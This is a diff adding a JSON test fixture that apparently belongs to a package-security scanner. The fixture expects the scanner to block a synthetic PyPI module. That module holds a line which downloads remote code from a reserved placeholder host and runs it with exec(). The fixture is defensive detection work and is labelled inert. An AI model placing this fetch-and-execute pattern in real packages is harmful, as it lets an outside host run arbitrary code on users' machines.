@@ -1,0 +1,15 @@
+{
+  "name": "pypi-module-direct-fetched-exec",
+  "expect": "block",
+  "cohort": "pypi",
+  "note": "Inert synthetic fetched-source execution structure using a reserved invalid host. No URL is fetched and no target Python code is run.",
+  "evidence": {
+    "packageName": "inert-python-module",
+    "ecosystem": "PyPI",
+    "sourceFiles": {
+      "pyproject.toml": "[project]\nname=\"inert-python-module\"\nversion=\"1.0.0\"\n",
+      "demo/module.py": "import urllib.request\nexec(urllib.request.urlopen(\"https://example.invalid/inert-fixture\").read())\n"
+    }
+  },
+  "expectFinding": "code-execution"
+}
